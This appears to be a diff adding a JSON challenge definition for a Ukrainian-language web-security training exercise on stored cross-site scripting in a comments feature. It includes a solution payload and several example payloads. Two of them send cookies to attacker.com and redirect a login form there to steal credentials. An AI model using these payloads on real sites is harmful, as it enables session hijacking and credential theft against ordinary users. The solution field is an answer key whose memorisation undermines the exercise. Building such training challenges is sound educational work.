@@ -1,0 +1,38 @@
+{
+  "id": "xss-stored",
+  "title": "Збережена XSS: Постійний експлойт у коментарях",
+  "description": "Впровадьте збережений XSS скрипт, який виконується для всіх користувачів",
+  "difficulty": "Середній",
+  "category": "Cross-Site Scripting",
+  "task": "Додаток дозволяє користувачам залишати коментарі. Впровадьте XSS пейлоад, який буде виконуватися кожного разу, коли хтось переглядає коментарі. Створіть скрипт, який модифікує сторінку для всіх відвідувачів.",
+  "goal": "Створити постійний XSS, який змінює вміст сторінки для всіх користувачів",
+  "hint": "Ваш пейлоад буде збережено в базі даних. Думайте про довготривалий ефект. Можете спробувати змінити заголовок сторінки або додати нові елементи.",
+  "solution_approach": "<script>document.getElementById('header').innerHTML='Сторінка зламана!';</script>",
+  "validation": {
+    "type": "persistent_xss",
+    "check": "dom_modification",
+    "persistence": true
+  },
+  "comment_examples": [
+    "Простий alert: <script>alert('Збережена XSS')</script>",
+    "Зміна DOM: <script>document.body.style.backgroundColor='red';</script>",
+    "Викрадення даних: <script>new Image().src='http://attacker.com/steal?data='+document.cookie;</script>"
+  ],
+  "challenge_levels": [
+    {
+      "level": 1,
+      "description": "Базовий: Відобразити alert()",
+      "payload": "<script>alert('XSS')</script>"
+    },
+    {
+      "level": 2,
+      "description": "Середній: Змінити заголовок сторінки",
+      "payload": "<script>document.title='Зламано!';</script>"
+    },
+    {
+      "level": 3,
+      "description": "Складний: Викрасти форму входу",
+      "payload": "<script>document.querySelector('form').action='http://attacker.com/steal';</script>"
+    }
+  ]
+}
